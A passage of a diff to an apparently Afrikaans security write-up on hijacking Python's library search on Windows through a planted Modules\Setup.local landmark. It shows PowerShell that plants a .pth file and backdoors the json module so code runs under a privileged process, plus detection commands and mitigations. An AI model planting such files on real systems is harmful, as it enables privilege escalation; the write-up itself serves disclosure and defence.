@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ Tydens normale werfinitialisering verwerk Python `.pth`-lêers in erkende site-p
 Opstartuitvoering word nie vereis nie. Nadat die legitieme biblioteekboom herskep is, backdoor 'n module wat 'n bevoorregte script voorspelbaar importeer. Byvoorbeeld, deur kode by die geplante `Lib\json\__init__.py` te voeg, word dit uitgevoer wanneer die slagoffer `json` importeer; deur 'n betroubare maar nie universeel geïmporteerde module te kies, kan die sneller minder opvallend wees.<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 Hierdie variant erf steeds die importing process token, maar dit hang daarvan af dat die target application die gewysigde module import. Behou die oorspronklike module se gedrag wanneer jy werklike software toets, anders kan die import misluk voordat die bedoelde privileged workflow voltooi is.<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Nuttige host pivots is die onverwagte landmark en library tree, gevolg deur ’n
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 Die stroomopwaartse regstelling verwyder die `VPATH\Modules\Setup.local`-terugval en maak `pybuilddir.txt` die enigste aanduiding van die build-boom. Verkies ’n vaste build of ’n per-gebruiker-installering wat met die huidige Python-installasiemanager bestuur word. Waar opgradering tydelik onmoontlik is, beskerm die opgeloste voorouer en skep vooraf `Modules` met beperkende ACLs; beheerde `._pth`-lêers of `PYTHONHOME` kan ook ontdekking verander, maar vereis verenigbaarheidstoetsing van die toepassing.<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
